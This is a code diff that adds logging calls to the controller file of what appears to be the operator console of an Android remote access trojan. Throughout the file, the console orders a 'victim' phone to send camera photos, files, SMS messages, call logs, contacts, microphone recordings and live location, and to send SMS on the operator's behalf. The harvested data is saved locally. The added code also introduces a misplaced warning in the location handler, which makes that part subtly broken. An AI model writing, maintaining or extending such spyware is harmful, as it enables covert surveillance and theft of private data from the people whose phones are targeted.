@@ -8,6 +8,10 @@ var socket = remote.getCurrentWebContents().victim;
 var homeDir = require('homedir');
 var path = require("path");
 
+// Logger for LabCtrl renderer process
+const { createLogger } = require('./assets/js/lib/logger');
+const logger = createLogger('LabCtrl.js', 'LabCtrl');
+
 var dataPath = path.join(homeDir(), CONSTANTS.dataDir);
 var downloadsPath = path.join(dataPath, CONSTANTS.downloadPath);
 var outputPath = path.join(dataPath, CONSTANTS.outputApkPath);
@@ -50,6 +54,8 @@ app.config(function($routeProvider) {
 
 
 
+
+
 //-----------------------LAB Controller (lab.htm)------------------------
 // controller for Lab.html and its views mic.html,camera.html..etc
 app.controller("LabCtrl", function($scope, $rootScope, $location) {
@@ -80,6 +86,7 @@ app.controller("LabCtrl", function($scope, $rootScope, $location) {
     // this victim who disconnected
     ipcRenderer.on('SocketIO:VictimDisconnected', (event) => {
         $rootScope.Log('Victim Disconnected', CONSTANTS.logStatus.FAIL);
+        logger.warn('Victim disconnected notification received');
     });
 
 
@@ -89,12 +96,7 @@ app.controller("LabCtrl", function($scope, $rootScope, $location) {
     }
 
 
-
-
-
 });
-
-
 
 
 
@@ -105,6 +107,7 @@ app.controller("CamCtrl", function($scope, $rootScope) {
     $camCtrl = $scope;
     $camCtrl.isSaveShown = false;
     var camera = CONSTANTS.orders.camera;
+    const camLogger = createLogger('CamCtrl.js', 'CamCtrl');
 
     // remove socket listner if the camera page is changed or destroied
     $camCtrl.$on('$destroy', () => {
@@ -113,10 +116,13 @@ app.controller("CamCtrl", function($scope, $rootScope) {
     });
 
 
+
     $rootScope.Log('Get cameras list');
+    camLogger.info('Requesting camera list from victim');
     $camCtrl.load = 'loading';
     // send order to victim to bring camera list
     socket.emit(ORDER, { order: camera, extra: 'camList' });
+
 
 
 
@@ -124,6 +130,7 @@ app.controller("CamCtrl", function($scope, $rootScope) {
     socket.on(camera, (data) => {
         if (data.camList == true) { // the rseponse is camera list
             $rootScope.Log('Cameras list arrived', CONSTANTS.logStatus.SUCCESS);
+            camLogger.info('Camera list received from victim');
             $camCtrl.cameras = data.list;
             $camCtrl.load = '';
             $camCtrl.selectedCam = $camCtrl.cameras[1];
@@ -131,6 +138,7 @@ app.controller("CamCtrl", function($scope, $rootScope) {
         } else if (data.image == true) { // the rseponse is picture
 
             $rootScope.Log('Picture arrived', CONSTANTS.logStatus.SUCCESS);
+            camLogger.info('Picture received from victim');
 
             // convert binary to base64
             var uint8Arr = new Uint8Array(data.buffer);
@@ -146,12 +154,15 @@ app.controller("CamCtrl", function($scope, $rootScope) {
 
             $camCtrl.savePhoto = () => {
                 $rootScope.Log('Saving picture..');
+                camLogger.info('Saving picture to disk');
                 var picPath = path.join(downloadsPath, Date.now() + ".jpg");
                 fs.outputFile(picPath, new Buffer(base64String, "base64"), (err) => {
                     if (!err)
                         $rootScope.Log('Picture saved on ' + picPath, CONSTANTS.logStatus.SUCCESS);
-                    else
+                    else {
                         $rootScope.Log('Saving picture failed', CONSTANTS.logStatus.FAIL);
+                        camLogger.error(`Failed to save picture: ${err.message}`, err);
+                    }
 
                 });
 
@@ -161,16 +172,21 @@ app.controller("CamCtrl", function($scope, $rootScope) {
     });
 
 
+
+
     $camCtrl.snap = () => {
         // send snap request to victim
         $rootScope.Log('Snap a picture');
+        camLogger.info(`Snap request sent, camera ID: ${$camCtrl.selectedCam.id}`);
         socket.emit(ORDER, { order: camera, extra: $camCtrl.selectedCam.id });
     }
 
 
 
 
+
 });
+
 
 
 
@@ -184,6 +200,7 @@ app.controller("FmCtrl", function($scope, $rootScope) {
     $fmCtrl.load = 'loading';
     $fmCtrl.files = [];
     var fileManager = CONSTANTS.orders.fileManager;
+    const fmLogger = createLogger('FmCtrl.js', 'FmCtrl');
 
 
     // remove socket listner
@@ -191,6 +208,8 @@ app.controller("FmCtrl", function($scope, $rootScope) {
         // release resources
         socket.removeAllListeners(fileManager);
     });
+
+
 
     // limit the ng-repeat
     // infinite scrolling
@@ -201,29 +220,36 @@ app.controller("FmCtrl", function($scope, $rootScope) {
 
     // send request to victim to bring files
     $rootScope.Log('Get files list');
+    fmLogger.info('Requesting file list from victim');
     // socket.emit(ORDER, { order: fileManager, extra: 'ls', path: '/' });
     socket.emit(ORDER, { order: fileManager, extra: 'ls', path: '/storage/emulated/0/' });
 
     socket.on(fileManager, (data) => {
         if (data.file == true) { // response with file's binary
             $rootScope.Log('Saving file..');
+            fmLogger.info(`Downloading file: ${data.name}`);
             var filePath = path.join(downloadsPath, data.name);
 
             // function to save the file to my local disk
             fs.outputFile(filePath, data.buffer, (err) => {
-                if (err)
+                if (err) {
                     $rootScope.Log('Saving file failed', CONSTANTS.logStatus.FAIL);
-                else
+                    fmLogger.error(`Failed to save file ${data.name}: ${err.message}`, err);
+                } else {
                     $rootScope.Log('File saved on ' + filePath, CONSTANTS.logStatus.SUCCESS);
+                    fmLogger.info(`File saved: ${filePath}`);
+                }
             });
 
         } else if (data.length != 0) { // response with files list
             $rootScope.Log('Files list arrived', CONSTANTS.logStatus.SUCCESS);
+            fmLogger.info(`File list received, ${data.length} items`);
             $fmCtrl.load = '';
             $fmCtrl.files = data;
             $fmCtrl.$apply();
         } else {
             $rootScope.Log('That directory is inaccessible', CONSTANTS.logStatus.FAIL);
+            fmLogger.warn('Directory inaccessible or empty');
             $fmCtrl.load = '';
             $fmCtrl.$apply();
         }
@@ -231,11 +257,14 @@ app.controller("FmCtrl", function($scope, $rootScope) {
     });
 
 
+
+
     // when foder is clicked
     $fmCtrl.getFiles = (file) => {
         if (file != null) {
             $fmCtrl.load = 'loading';
             $rootScope.Log('Get ' + file);
+            fmLogger.info(`Listing directory: ${file}`);
             socket.emit(ORDER, { order: fileManager, extra: 'ls', path: '/' + file });
         }
     };
@@ -244,6 +273,7 @@ app.controller("FmCtrl", function($scope, $rootScope) {
     // send request to bring file's' binary
     $fmCtrl.saveFile = (file) => {
         $rootScope.Log('Downloading ' + '/' + file);
+        fmLogger.info(`Download requested: ${file}`);
         socket.emit(ORDER, { order: fileManager, extra: 'dl', path: '/' + file });
     }
 
@@ -263,6 +293,7 @@ app.controller("SMSCtrl", function($scope, $rootScope) {
     $SMSCtrl.smsList = [];
     $('.menu .item')
         .tab();
+    const smsLogger = createLogger('SMSCtrl.js', 'SMSCtrl');
 
     $SMSCtrl.$on('$destroy', () => {
         // release resources, cancel Listner...
@@ -270,11 +301,14 @@ app.controller("SMSCtrl", function($scope, $rootScope) {
     });
 
 
+
+
     // send request to victim to bring all sms
     $SMSCtrl.getSMSList = () => {
         $SMSCtrl.load = 'loading';
         $SMSCtrl.barLimit = 50;
         $rootScope.Log('Get SMS list..');
+        smsLogger.info('Requesting SMS list from victim');
         socket.emit(ORDER, { order: sms, extra: 'ls' });
     }
 
@@ -285,6 +319,7 @@ app.controller("SMSCtrl", function($scope, $rootScope) {
     // send request to victim to send sms
     $SMSCtrl.SendSMS = (phoneNo, msg) => {
         $rootScope.Log('Sending SMS..');
+        smsLogger.info(`Sending SMS to ${phoneNo}`);
         socket.emit(ORDER, { order: sms, extra: 'sendSMS', to: phoneNo, sms: msg });
     }
 
@@ -295,6 +330,8 @@ app.controller("SMSCtrl", function($scope, $rootScope) {
             return;
 
 
+
+
         var csvRows = [];
         for (var i = 0; i < $SMSCtrl.smsList.length; i++) {
             csvRows.push($SMSCtrl.smsList[i].phoneNo + "," + $SMSCtrl.smsList[i].msg);
@@ -303,15 +340,22 @@ app.controller("SMSCtrl", function($scope, $rootScope) {
         var csvStr = csvRows.join("\n");
         var csvPath = path.join(downloadsPath, "SMS_" + Date.now() + ".csv");
         $rootScope.Log("Saving SMS List...");
+        smsLogger.info(`Saving SMS list to CSV: ${csvPath}`);
         fs.outputFile(csvPath, csvStr, (error) => {
-            if (error)
+            if (error) {
                 $rootScope.Log("Saving " + csvPath + " Failed", CONSTANTS.logStatus.FAIL);
-            else
+                smsLogger.error(`Failed to save SMS CSV: ${error.message}`, error);
+            } else {
                 $rootScope.Log("SMS List Saved on " + csvPath, CONSTANTS.logStatus.SUCCESS);
+                smsLogger.info(`SMS list saved: ${csvPath}`);
+            }
 
         });
 
     }
+
+
+
 
 
     //listening for victim response
@@ -319,21 +363,26 @@ app.controller("SMSCtrl", function($scope, $rootScope) {
         if (data.smsList) {
             $SMSCtrl.load = '';
             $rootScope.Log('SMS list arrived', CONSTANTS.logStatus.SUCCESS);
+            smsLogger.info(`SMS list received, ${data.smsList.length} messages`);
             $SMSCtrl.smsList = data.smsList;
             $SMSCtrl.smsSize = data.smsList.length;
             $SMSCtrl.$apply();
         } else {
-            if (data == true)
+            if (data == true) {
                 $rootScope.Log('SMS sent', CONSTANTS.logStatus.SUCCESS);
-            else
+                smsLogger.info('SMS sent confirmation received');
+            } else {
                 $rootScope.Log('SMS not sent', CONSTANTS.logStatus.FAIL);
+                smsLogger.warn('SMS send failed');
+            }
         }
     });
 
 
 
-});
 
+
+});
 
 
 
@@ -349,6 +398,7 @@ app.controller("CallsCtrl", function($scope, $rootScope) {
     $CallsCtrl = $scope;
     $CallsCtrl.callsList = [];
     var calls = CONSTANTS.orders.calls;
+    const callsLogger = createLogger('CallsCtrl.js', 'CallsCtrl');
 
     $CallsCtrl.$on('$destroy', () => {
         // release resources, cancel Listner...
@@ -357,13 +407,19 @@ app.controller("CallsCtrl", function($scope, $rootScope) {
 
     $CallsCtrl.load = 'loading';
     $rootScope.Log('Get Calls list..');
+    callsLogger.info('Requesting call logs from victim');
     socket.emit(ORDER, { order: calls });
+
+
 
 
     $CallsCtrl.barLimit = 50;
     $CallsCtrl.increaseLimit = () => {
         $CallsCtrl.barLimit += 50;
     }
+
+
+
 
 
     $CallsCtrl.SaveCalls = () => {
@@ -380,11 +436,15 @@ app.controller("CallsCtrl", function($scope, $rootScope) {
         var csvStr = csvRows.join("\n");
         var csvPath = path.join(downloadsPath, "Calls_" + Date.now() + ".csv");
         $rootScope.Log("Saving Calls List...");
+        callsLogger.info(`Saving call logs to CSV: ${csvPath}`);
         fs.outputFile(csvPath, csvStr, (error) => {
-            if (error)
+            if (error) {
                 $rootScope.Log("Saving " + csvPath + " Failed", CONSTANTS.logStatus.FAIL);
-            else
+                callsLogger.error(`Failed to save calls CSV: ${error.message}`, error);
+            } else {
                 $rootScope.Log("Calls List Saved on " + csvPath, CONSTANTS.logStatus.SUCCESS);
+                callsLogger.info(`Call logs saved: ${csvPath}`);
+            }
 
         });
 
@@ -394,6 +454,7 @@ app.controller("CallsCtrl", function($scope, $rootScope) {
         if (data.callsList) {
             $CallsCtrl.load = '';
             $rootScope.Log('Calls list arrived', CONSTANTS.logStatus.SUCCESS);
+            callsLogger.info(`Call logs received, ${data.callsList.length} entries`);
             $CallsCtrl.callsList = data.callsList;
             $CallsCtrl.logsSize = data.callsList.length;
             $CallsCtrl.$apply();
@@ -402,7 +463,13 @@ app.controller("CallsCtrl", function($scope, $rootScope) {
 
 
 
+
+
 });
+
+
+
+
 
 
 
@@ -414,6 +481,7 @@ app.controller("ContCtrl", function($scope, $rootScope) {
     $ContCtrl = $scope;
     $ContCtrl.contactsList = [];
     var contacts = CONSTANTS.orders.contacts;
+    const contLogger = createLogger('ContCtrl.js', 'ContCtrl');
 
     $ContCtrl.$on('$destroy', () => {
         // release resources, cancel Listner...
@@ -422,6 +490,7 @@ app.controller("ContCtrl", function($scope, $rootScope) {
 
     $ContCtrl.load = 'loading';
     $rootScope.Log('Get Contacts list..');
+    contLogger.info('Requesting contacts list from victim');
     socket.emit(ORDER, { order: contacts });
 
     $ContCtrl.barLimit = 50;
@@ -442,11 +511,15 @@ app.controller("ContCtrl", function($scope, $rootScope) {
         var csvStr = csvRows.join("\n");
         var csvPath = path.join(downloadsPath, "Contacts_" + Date.now() + ".csv");
         $rootScope.Log("Saving Contacts List...");
+        contLogger.info(`Saving contacts to CSV: ${csvPath}`);
         fs.outputFile(csvPath, csvStr, (error) => {
-            if (error)
+            if (error) {
                 $rootScope.Log("Saving " + csvPath + " Failed", CONSTANTS.logStatus.FAIL);
-            else
+                contLogger.error(`Failed to save contacts CSV: ${error.message}`, error);
+            } else {
                 $rootScope.Log("Contacts List Saved on " + csvPath, CONSTANTS.logStatus.SUCCESS);
+                contLogger.info(`Contacts saved: ${csvPath}`);
+            }
 
         });
 
@@ -456,6 +529,7 @@ app.controller("ContCtrl", function($scope, $rootScope) {
         if (data.contactsList) {
             $ContCtrl.load = '';
             $rootScope.Log('Contacts list arrived', CONSTANTS.logStatus.SUCCESS);
+            contLogger.info(`Contacts list received, ${data.contactsList.length} entries`);
             $ContCtrl.contactsList = data.contactsList;
             $ContCtrl.contactsSize = data.contactsList.length;
             $ContCtrl.$apply();
@@ -471,12 +545,16 @@ app.controller("ContCtrl", function($scope, $rootScope) {
 
 
 
+
+
+
 //-----------------------Mic Controller (mic.htm)------------------------
 // Mic controller
 app.controller("MicCtrl", function($scope, $rootScope) {
     $MicCtrl = $scope;
     $MicCtrl.isAudio = true;
     var mic = CONSTANTS.orders.mic;
+    const micLogger = createLogger('MicCtrl.js', 'MicCtrl');
 
     $MicCtrl.$on('$destroy', function() {
         // release resources, cancel Listner...
@@ -488,6 +566,7 @@ app.controller("MicCtrl", function($scope, $rootScope) {
         if (seconds) {
             if (seconds > 0) {
                 $rootScope.Log('Recording ' + seconds + "'s...");
+                micLogger.info(`Recording audio for ${seconds} seconds`);
                 socket.emit(ORDER, { order: mic, sec: seconds });
             } else
                 $rootScope.Log('Seconds must be more than 0');
@@ -497,9 +576,13 @@ app.controller("MicCtrl", function($scope, $rootScope) {
     }
 
 
+
+
+
     socket.on(mic, (data) => {
         if (data.file == true) {
             $rootScope.Log('Audio arrived', CONSTANTS.logStatus.SUCCESS);
+            micLogger.info('Audio recording received from victim');
 
             var player = document.getElementById('player');
             var sourceMp3 = document.getElementById('sourceMp3');
@@ -518,16 +601,23 @@ app.controller("MicCtrl", function($scope, $rootScope) {
 
             $MicCtrl.SaveAudio = () => {
                 $rootScope.Log('Saving file..');
+                micLogger.info(`Saving audio file: ${data.name}`);
                 var filePath = path.join(downloadsPath, data.name);
                 fs.outputFile(filePath, data.buffer, (err) => {
-                    if (err)
+                    if (err) {
                         $rootScope.Log('Saving file failed', CONSTANTS.logStatus.FAIL);
-                    else
+                        micLogger.error(`Failed to save audio: ${err.message}`, err);
+                    } else {
                         $rootScope.Log('File saved on ' + filePath, CONSTANTS.logStatus.SUCCESS);
+                        micLogger.info(`Audio saved: ${filePath}`);
+                    }
                 });
 
 
+
+
             };
+
 
 
 
@@ -540,16 +630,23 @@ app.controller("MicCtrl", function($scope, $rootScope) {
 
 
 
+
+
+
+
 //-----------------------Location Controller (location.htm)------------------------
 // Location controller
 app.controller("LocCtrl", function($scope, $rootScope) {
     $LocCtrl = $scope;
     var location = CONSTANTS.orders.location;
+    const locLogger = createLogger('LocCtrl.js', 'LocCtrl');
 
     $LocCtrl.$on('$destroy', () => {
         // release resources, cancel Listner...
         socket.removeAllListeners(location);
     });
+
+
 
 
     var map = L.map('mapid').setView([51.505, -0.09], 13);
@@ -559,25 +656,33 @@ app.controller("LocCtrl", function($scope, $rootScope) {
 
         $LocCtrl.load = 'loading';
         $rootScope.Log('Get Location..');
+        locLogger.info('Requesting location from victim');
         socket.emit(ORDER, { order: location });
 
     }
 
 
 
+
+
     $LocCtrl.load = 'loading';
     $rootScope.Log('Get Location..');
+    locLogger.info('Initial location request');
     socket.emit(ORDER, { order: location });
+
+
 
 
     var marker;
     socket.on(location, (data) => {
         $LocCtrl.load = '';
         if (data.enable) {
-            if (data.lat == 0 && data.lng == 0)
+            if (data.lat == 0 && data.lng == 0) {
                 $rootScope.Log('Try to Refresh', CONSTANTS.logStatus.FAIL);
-            else {
+                locLogger.warn('Location received but coordinates are 0,0');
+            } else {
                 $rootScope.Log('Location arrived => ' + data.lat + "," + data.lng, CONSTANTS.logStatus.SUCCESS);
+                locLogger.info(`Location received: ${data.lat}, ${data.lng}`);
                 var victimLoc = new L.LatLng(data.lat, data.lng);
                 if (!marker)
                     var marker = L.marker(victimLoc).addTo(map);
@@ -588,6 +693,7 @@ app.controller("LocCtrl", function($scope, $rootScope) {
             }
         } else
             $rootScope.Log('Location Service is not enabled on Victim\'s Device', CONSTANTS.logStatus.FAIL);
+        locLogger.warn('Location service disabled on victim device');
 
     });
 
